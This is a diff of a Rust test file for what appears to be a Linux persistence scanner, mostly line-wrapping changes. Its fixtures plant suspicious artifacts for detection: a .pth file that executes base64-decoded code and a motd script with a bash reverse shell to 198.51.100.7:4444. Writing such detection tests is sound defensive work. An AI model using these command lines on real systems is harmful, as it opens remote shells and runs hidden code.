@@ -88,7 +88,11 @@ fn python_startup_files() {
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     package(root, "python3", &[("/usr/lib/python3/dist-packages/ok.pth", "import sys\n")]);
     write(root, "/usr/lib/python3/dist-packages/ok.pth", "import sys\n");
-    write(root, "/home/anna/.local/lib/python3.13/site-packages/bad.pth", "import os; exec(__import__('base64').b64decode('x'))\n");
+    write(
+        root,
+        "/home/anna/.local/lib/python3.13/site-packages/bad.pth",
+        "import os; exec(__import__('base64').b64decode('x'))\n",
+    );
     write(root, "/home/anna/.local/lib/python3.13/site-packages/paths.pth", "/home/anna/src\n");
     write(root, "/home/anna/code/p/.venv/lib/python3.13/site-packages/_virtualenv.pth", "import _virtualenv\n");
     write(root, "/usr/local/lib/python3.13/dist-packages/sitecustomize.py", "# hello\nimport sys\n");
@@ -104,7 +108,13 @@ fn python_startup_files() {
 fn editors_and_the_programs_that_open_files() {
     let json = r#"[{"identifier":{"id":"pub.good"},"location":{"path":"/x/pub.good-1"},"metadata":{"source":"gallery"}},{"identifier":{"id":"pub.file"},"relativeLocation":"pub.file-1","metadata":{"source":"vsix"}}]"#;
     assert_eq!(listed_extensions(json).len(), 2);
-    assert_eq!(mime_handlers("[Default Applications]\ntext/html=a.desktop;b.desktop;\n[Removed Associations]\ntext/plain=c.desktop;\n").len(), 2);
+    assert_eq!(
+        mime_handlers(
+            "[Default Applications]\ntext/html=a.desktop;b.desktop;\n[Removed Associations]\ntext/plain=c.desktop;\n"
+        )
+        .len(),
+        2
+    );
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
@@ -118,20 +128,36 @@ fn editors_and_the_programs_that_open_files() {
         write(root, &format!("{base}/{folder}/package.json"), "{}");
     }
     write(root, "/home/anna/.config/mimeapps.list", "[Default Applications]\nx-scheme-handler/https=web.desktop;\nx-scheme-handler/app-login=login.desktop;\ntext/csv=calc.desktop;\n");
-    write(root, "/home/anna/.local/share/applications/web.desktop", "[Desktop Entry]\nExec=/home/anna/bin/browser %u\n");
+    write(
+        root,
+        "/home/anna/.local/share/applications/web.desktop",
+        "[Desktop Entry]\nExec=/home/anna/bin/browser %u\n",
+    );
     write(root, "/home/anna/.local/share/applications/login.desktop", "[Desktop Entry]\nExec=/usr/bin/true %u\n");
     write(root, "/usr/share/applications/calc.desktop", "[Desktop Entry]\nExec=/usr/bin/calc %u\n");
     let report = scan(root, &[ModuleId::Persistence, ModuleId::DesktopSession]);
     assert_eq!(levels(&report, "PERS-EDITOR-SCRIPT"), vec![Severity::High]);
     let extensions = of(&report, "PERS-EDITOR-EXTENSION");
     assert_eq!(extensions[0].severity, Severity::Low);
-    assert!(extensions[0].evidence.contains("pub.file") && extensions[0].evidence.contains("hand.made-1") && !extensions[0].evidence.contains("pub.good"));
+    assert!(
+        extensions[0].evidence.contains("pub.file")
+            && extensions[0].evidence.contains("hand.made-1")
+            && !extensions[0].evidence.contains("pub.good")
+    );
     let handlers = of(&report, "PERS-MIME-HANDLER");
     assert_eq!(handlers.len(), 1);
     assert_eq!(handlers[0].severity, Severity::Medium);
-    assert!(handlers[0].evidence.contains("web.desktop") && handlers[0].evidence.contains("login.desktop") && !handlers[0].evidence.contains("calc.desktop"));
+    assert!(
+        handlers[0].evidence.contains("web.desktop")
+            && handlers[0].evidence.contains("login.desktop")
+            && !handlers[0].evidence.contains("calc.desktop")
+    );
 
-    write(root, &format!("{base}/extensions.json"), r#"[{"identifier":{"id":"new.one"},"metadata":{"source":"gallery"}}]"#);
+    write(
+        root,
+        &format!("{base}/extensions.json"),
+        r#"[{"identifier":{"id":"new.one"},"metadata":{"source":"gallery"}}]"#,
+    );
     let after = scan(root, &[ModuleId::Persistence]);
     let (changes, _) = baseline::compare(&Baseline::from_report(&report), &after.inventory, &after.modules);
     assert!(changes.iter().any(|f| f.rule == "BASE-EDITOR-NEW" && f.title.ends_with("new.one")));
@@ -139,8 +165,14 @@ fn editors_and_the_programs_that_open_files() {
 
 #[test]
 fn login_rotation_proxies_and_triggers() {
-    assert_eq!(logrotate_scripts("/var/log/x {\n  postrotate\n    kill -HUP 1\n  endscript\n  weekly\n}\n"), vec!["kill -HUP 1"]);
-    assert_eq!(proxy_settings("/etc/wgetrc", "#https_proxy = http://example.org\nhttp_proxy = http://p:3128\n").len(), 1);
+    assert_eq!(
+        logrotate_scripts("/var/log/x {\n  postrotate\n    kill -HUP 1\n  endscript\n  weekly\n}\n"),
+        vec!["kill -HUP 1"]
+    );
+    assert_eq!(
+        proxy_settings("/etc/wgetrc", "#https_proxy = http://example.org\nhttp_proxy = http://p:3128\n").len(),
+        1
+    );
     assert_eq!(proxy_settings("/h/.curlrc", "--proxy http://p:1\nsilent\n").len(), 1);
     assert_eq!(proxy_settings("/h/.gitconfig", "[core]\nproxy=x\n[http]\nproxy = http://p:1\n").len(), 1);
     assert!(is_proxy_variable("HTTPS_PROXY") && !is_proxy_variable("NO_PROXY"));
@@ -153,7 +185,14 @@ fn login_rotation_proxies_and_triggers() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
-    package(root, "base", &[("/etc/update-motd.d/10-uname", "#!/bin/sh\nuname\n"), ("/etc/logrotate.d/ok", "x {\npostrotate\n true\nendscript\n}\n")]);
+    package(
+        root,
+        "base",
+        &[
+            ("/etc/update-motd.d/10-uname", "#!/bin/sh\nuname\n"),
+            ("/etc/logrotate.d/ok", "x {\npostrotate\n true\nendscript\n}\n"),
+        ],
+    );
     program(root, "/etc/update-motd.d/10-uname", "#!/bin/sh\nuname\n");
     write(root, "/etc/logrotate.d/ok", "x {\npostrotate\n true\nendscript\n}\n");
     program(root, "/etc/update-motd.d/99-x", "#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n");
@@ -162,7 +201,11 @@ fn login_rotation_proxies_and_triggers() {
     write(root, "/etc/environment", "https_proxy=http://anna:topsecret@198.51.100.9:3128\n");
     write(root, "/home/anna/.curlrc", "proxy = http://127.0.0.1:8080\n");
     write(root, "/home/anna/net/auto.pac", "function FindProxyForURL(url, host) { return 'DIRECT'; }\n");
-    write(root, "/etc/systemd/system/watch.path", "[Path]\nPathChanged=/etc/passwd\nUnit=watch.service\n[Install]\nWantedBy=multi-user.target\n");
+    write(
+        root,
+        "/etc/systemd/system/watch.path",
+        "[Path]\nPathChanged=/etc/passwd\nUnit=watch.service\n[Install]\nWantedBy=multi-user.target\n",
+    );
     link(root, "/etc/systemd/system/multi-user.target.wants/watch.path", "/etc/systemd/system/watch.path");
     write(root, "/run/systemd/transient/run-1.socket", "[Socket]\nListenStream=4444\n");
     let report = scan(root, &[ModuleId::Persistence]);
@@ -173,7 +216,12 @@ fn login_rotation_proxies_and_triggers() {
     assert!(!serde_json::to_string(&report).expect("json").contains("topsecret"));
     assert_eq!(levels(&report, "PERS-PAC-FILE"), vec![Severity::Low]);
     let local = of(&report, "PERS-SYSTEMD-LOCAL");
-    assert!(local.iter().any(|f| f.severity == Severity::Medium && f.title.contains("path trigger") && f.evidence.contains("PathChanged=/etc/passwd")), "{local:?}");
+    assert!(
+        local.iter().any(|f| f.severity == Severity::Medium
+            && f.title.contains("path trigger")
+            && f.evidence.contains("PathChanged=/etc/passwd")),
+        "{local:?}"
+    );
     assert_eq!(levels(&report, "PERS-TRIGGER-UNIT"), vec![Severity::Medium]);
 }
 
@@ -187,7 +235,10 @@ fn files_of_no_package_and_local_packages() {
     let status = "Package: dpkg\nStatus: install ok installed\nVersion: 1.22\n\nPackage: own\nStatus: install ok installed\nMaintainer: x\nVersion: 1\n\nPackage: sudo\nStatus: install ok installed\nVersion: 9.9\n\nPackage: gone\nStatus: deinstall ok config-files\nVersion: 1\n\nPackage: linux-image-1\nStatus: install ok installed\nMaintainer: Debian Kernel Team <x@lists.debian.org>\nVersion: 1\n\nPackage: waiting\nStatus: install ok installed\nVersion: 1.0\n";
     let installed = installed_packages(status);
     assert_eq!(installed.len(), 5);
-    let offered: HashMap<String, Vec<String>> = [("dpkg", "1.22"), ("sudo", "9.5"), ("waiting", "1.1")].iter().map(|(n, v)| (n.to_string(), vec![v.to_string()])).collect();
+    let offered: HashMap<String, Vec<String>> = [("dpkg", "1.22"), ("sudo", "9.5"), ("waiting", "1.1")]
+        .iter()
+        .map(|(n, v)| (n.to_string(), vec![v.to_string()]))
+        .collect();
     let mut apt = AptRecords::default();
     apt.read_history("Commandline: apt upgrade\nInstall: linux-image-1:amd64 (1, automatic)\n");
     let local = local_packages(&installed, &offered, &apt);
@@ -199,8 +250,16 @@ fn files_of_no_package_and_local_packages() {
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/var/lib/dpkg/status", status);
-    write(root, "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages", "Package: dpkg\nVersion: 1.22\n\nPackage: sudo\nVersion: 9.5\n\nPackage: waiting\nVersion: 1.1\n");
-    package(root, "libc", &[("/usr/lib/x86_64-linux-gnu/libc.so.6", "\u{7f}ELFlibc"), ("/usr/lib/cups/backend-available/lpd", "backend")]);
+    write(
+        root,
+        "/var/lib/apt/lists/deb.debian.org_dists_trixie_main_binary-amd64_Packages",
+        "Package: dpkg\nVersion: 1.22\n\nPackage: sudo\nVersion: 9.5\n\nPackage: waiting\nVersion: 1.1\n",
+    );
+    package(
+        root,
+        "libc",
+        &[("/usr/lib/x86_64-linux-gnu/libc.so.6", "\u{7f}ELFlibc"), ("/usr/lib/cups/backend-available/lpd", "backend")],
+    );
     program(root, "/usr/lib/x86_64-linux-gnu/libc.so.6", "\u{7f}ELFlibc");
     // a copy a package makes when it is installed
     program(root, "/usr/lib/cups/backend/lpd", "backend");
@@ -214,11 +273,23 @@ fn files_of_no_package_and_local_packages() {
     let report = scan(root, &[ModuleId::Persistence]);
     assert_eq!(levels(&report, "PERS-UNOWNED-LIB"), vec![Severity::Medium, Severity::High]);
     let text: String = of(&report, "PERS-UNOWNED-LIB").iter().map(|f| f.evidence.clone()).collect();
-    assert!(text.contains("libevil.so") && text.contains("pam_x.so") && !text.contains("lpd") && !text.contains("mdns") && !text.contains("notes.txt") && !text.contains("modules"), "{text}");
+    assert!(
+        text.contains("libevil.so")
+            && text.contains("pam_x.so")
+            && !text.contains("lpd")
+            && !text.contains("mdns")
+            && !text.contains("notes.txt")
+            && !text.contains("modules"),
+        "{text}"
+    );
     assert_eq!(levels(&report, "PERS-UNOWNED-SYSTEM"), vec![Severity::Low]);
     assert_eq!(levels(&report, "PERS-LOCAL-PACKAGE"), vec![Severity::Low]);
     assert_eq!(levels(&report, "PERS-PKG-NEWER"), vec![Severity::Medium]);
-    write(root, "/var/lib/dpkg/status", &format!("{status}\nPackage: planted\nStatus: install ok installed\nVersion: 1\n"));
+    write(
+        root,
+        "/var/lib/dpkg/status",
+        &format!("{status}\nPackage: planted\nStatus: install ok installed\nVersion: 1\n"),
+    );
     let after = scan(root, &[ModuleId::Persistence]);
     let (changes, _) = baseline::compare(&Baseline::from_report(&report), &after.inventory, &after.modules);
     assert_eq!(changes.iter().filter(|f| f.rule == "BASE-LOCAL-PACKAGE").count(), 1);
@@ -232,7 +303,13 @@ fn firewall_and_rights_of_programs() {
     let ufw = "table ip filter {\n chain INPUT {\n  type filter hook input priority filter; policy drop;\n  counter packets 1 bytes 2 jump ufw-before-input\n }\n chain ufw-user-input {\n  ip saddr 203.0.113.5 counter packets 0 bytes 0 accept\n  ip saddr 192.168.1.5 accept\n  tcp dport 22 ip saddr 203.0.113.9 accept\n }\n}\n";
     let rules = read_ruleset(ufw);
     assert!(rules.protects);
-    assert_eq!(rules.public_allows, vec!["chain ufw-user-input: ip saddr 203.0.113.5 accept", "chain ufw-user-input: tcp dport 22 ip saddr 203.0.113.9 accept"]);
+    assert_eq!(
+        rules.public_allows,
+        vec![
+            "chain ufw-user-input: ip saddr 203.0.113.5 accept",
+            "chain ufw-user-input: tcp dport 22 ip saddr 203.0.113.9 accept"
+        ]
+    );
     // anti-spoofing drops and forwarding rules are no protection
     let vpn = "table ip filter {\n chain INPUT {\n  type filter hook input priority filter; policy accept;\n }\n chain ts-input {\n  ip saddr 100.64.0.0/10 counter drop\n }\n chain FORWARD {\n  type filter hook forward priority filter; policy drop;\n  reject\n }\n}\n";
     assert!(!read_ruleset(vpn).protects);
@@ -281,9 +358,18 @@ fn boot_files_on_the_efi_partition() {
 #[test]
 fn new_kinds_are_newly_tracked() {
     for path in [
-        "/home/anna/.local/lib/python3.13/site-packages/x.pth", "/usr/local/lib/python3.13/dist-packages/sitecustomize.py", "/home/anna/.vimrc",
-        "/home/anna/.config/nvim/init.lua", "/home/anna/.config/mimeapps.list", "/etc/update-motd.d/99", "/etc/logrotate.d/x", "/etc/ufw/user.rules",
-        "/home/anna/.curlrc", "/etc/wgetrc", "/home/anna/a.pac", "/etc/systemd/system/mnt-data.mount",
+        "/home/anna/.local/lib/python3.13/site-packages/x.pth",
+        "/usr/local/lib/python3.13/dist-packages/sitecustomize.py",
+        "/home/anna/.vimrc",
+        "/home/anna/.config/nvim/init.lua",
+        "/home/anna/.config/mimeapps.list",
+        "/etc/update-motd.d/99",
+        "/etc/logrotate.d/x",
+        "/etc/ufw/user.rules",
+        "/home/anna/.curlrc",
+        "/etc/wgetrc",
+        "/home/anna/a.pac",
+        "/etc/systemd/system/mnt-data.mount",
     ] {
         assert!(newly_tracked(path), "{path}");
     }
